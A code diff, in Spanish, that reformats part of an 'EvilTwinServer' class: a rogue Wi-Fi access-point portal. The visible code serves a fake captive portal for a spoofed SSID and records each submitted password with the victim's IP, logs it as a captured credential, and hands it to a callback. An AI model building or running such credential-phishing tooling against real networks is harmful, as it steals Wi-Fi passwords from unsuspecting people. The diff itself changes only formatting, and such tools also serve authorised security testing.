@@ -5,7 +5,8 @@ import logging
 import socket
 import sys
 import threading
-from typing import TYPE_CHECKING, Callable
+from collections.abc import Callable
+from typing import TYPE_CHECKING
 
 from evil_twin_events import EventBus, EventoCaptura
 from evil_twin_renderer import PortalRenderer
@@ -68,8 +69,7 @@ class EvilTwinServer:
         bus: EventBus | None = None,
         renderer: PortalRenderer | None = None,
         store: CapturaStore | None = None,
-        on_capture: Callable[[str, str, str],
-                             None] | None = None,  # <-- NUEVO CALLBACK
+        on_capture: Callable[[str, str, str], None] | None = None,  # <-- NUEVO CALLBACK
     ) -> None:
         self.ssid = ssid
         self.host = host
@@ -81,7 +81,7 @@ class EvilTwinServer:
         self._store = store or CapturaStore()
         self._on_capture = on_capture  # <-- GUARDAMOS EL CALLBACK
 
-        self._srv:  make_server | None = None
+        self._srv: make_server | None = None
         self._hilo: threading.Thread | None = None
         self._lock = threading.Lock()
 
@@ -94,8 +94,7 @@ class EvilTwinServer:
                     f"El servidor ya está activo en {self.host}:{self.port}."
                 )
             _verificar_puerto(self.host, self.port)
-            self._srv = make_server(
-                self.host, self.port, self._app, threaded=True)
+            self._srv = make_server(self.host, self.port, self._app, threaded=True)
             self._hilo = threading.Thread(
                 target=self._srv.serve_forever,
                 daemon=True,
@@ -163,13 +162,16 @@ class EvilTwinServer:
                 client_ip = request.remote_addr or "unknown"
 
                 self._log_info(
-                    f"Credencial capturada — SSID: {self.ssid} — IP: {client_ip}")
+                    f"Credencial capturada — SSID: {self.ssid} — IP: {client_ip}"
+                )
 
-                self._bus.emitir(EventoCaptura(
-                    ssid=self.ssid,
-                    password=password,
-                    total=total,
-                ))
+                self._bus.emitir(
+                    EventoCaptura(
+                        ssid=self.ssid,
+                        password=password,
+                        total=total,
+                    )
+                )
 
                 if self._on_capture:
                     self._on_capture(self.ssid, password, client_ip)
